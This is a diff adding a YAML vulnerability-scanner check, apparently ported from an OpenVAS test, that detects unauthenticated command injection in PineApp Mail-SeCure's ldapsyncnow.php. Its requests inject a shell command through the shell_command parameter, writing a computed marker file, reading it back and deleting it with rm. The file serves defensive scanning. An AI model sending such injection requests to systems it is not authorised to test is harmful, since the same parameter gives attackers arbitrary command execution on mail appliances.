@@ -1,0 +1,111 @@
+# PineApp Mail-SeCure — unauthenticated command injection in /admin/ldapsyncnow.php (BID 61474, 2013)
+#
+# ldapsyncnow.php of the PineApp Mail-SeCure web interface (default port 7443) passes the shell_command parameter to a
+# shell without authentication. No CVE is assigned. The command output is not returned, so the proof writes into a file
+# under /admin/ and reads it back.
+#
+# Detection (QoD 97, confirmed command execution): the landing page must name PineApp; then
+#   GET /admin/ldapsyncnow.php?sync_now=1&shell_command=echo NOCTIS$((<a>+<b>))Z>./<random>.txt;
+# (percent-encoded) writes the marker file, GET /admin/<random>.txt must hold "NOCTIS<a+b>Z" (only a shell computes the
+# sum), and the file is removed again with rm. A device that merely serves back a file it already holds, or reflects
+# the parameter, never produces the sum. The write is a small random-named text file that is deleted straight away,
+# hence category rce + intrusive.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_pineapp_mailsecure_61474.nasl (GPL-2.0-only), which writes "id" output to
+# the file. Improvement over the NVT: a benign computed marker instead of "id", and the file is removed unconditionally.
+uid: 508cdfde-867b-416f-bdfb-8a586e57fff6
+name: "PineApp Mail-SeCure ldapsyncnow.php command injection"
+description: |
+  Detects the unauthenticated command injection in /admin/ldapsyncnow.php of PineApp Mail-SeCure, which passes the
+  shell_command parameter to a shell.
+
+  The test first checks that the landing page identifies PineApp. It then sends a command that writes an echo of a
+  marker with a shell arithmetic expansion of two random numbers into a random-named text file under /admin/, fetches
+  that file and reports the vulnerability when it contains the computed sum, which only a shell evaluating the
+  parameter can produce. The file is removed again before the test ends.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [pineapp, mail-secure, command-injection, rce, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# References: OpenVAS/Greenbone NASL 2013/gb_pineapp_mailsecure_61474.nasl (GPL-2.0-only); BID 61474
+
+steps:
+  - id: init-landing
+    action: set_var
+    var_name: landing
+    var_value: {status: 0, body: ""}
+
+  - id: landing
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: landing
+
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ a: a, b: b, file: "noctis" + rand_hex(4) + ".txt", marker: "NOCTIS" + (a + b) + "Z" }
+    store_as: q
+
+  - id: init-read
+    action: set_var
+    var_name: read
+    var_value: {status: 0, body: ""}
+
+  - id: write
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/admin/ldapsyncnow.php?sync_now=1&shell_command=echo%20NOCTIS%24%28%28{{q.a}}%2B{{q.b}}%29%29Z%3E.%2F{{q.file}}%3B"
+    condition: 'landing.status > 0 && stridx(landing.body, "PineApp") >= 0'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: write
+
+  - id: read
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/admin/{{q.file}}"
+    condition: 'landing.status > 0 && stridx(landing.body, "PineApp") >= 0'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: read
+
+  - id: cleanup
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/admin/ldapsyncnow.php?sync_now=1&shell_command=rm%20.%2F{{q.file}}%3B"
+    condition: 'landing.status > 0 && stridx(landing.body, "PineApp") >= 0'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: cleanup
+
+  - id: report
+    action: match
+    source: read.body
+    pattern: "NOCTIS[0-9]+Z"
+    condition: 'read.status == 200 && stridx(read.body, q.marker) >= 0'
+    on_match:
+      finding:
+        title: "PineApp Mail-SeCure ldapsyncnow.php command injection"
+        description: "ldapsyncnow.php ran the shell_command parameter in a shell without authentication: a command writing a shell arithmetic expansion of two random numbers into a text file produced their sum when the file was fetched, so an attacker can run arbitrary commands on the appliance."
+        remediation: "Apply the vendor update for PineApp Mail-SeCure, restrict the administration interface to trusted networks and retire the appliance if it is no longer supported."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "ldapsyncnow.php wrote the computed marker {{q.marker}} into /admin/{{q.file}}, which was then removed"
+      stop: true
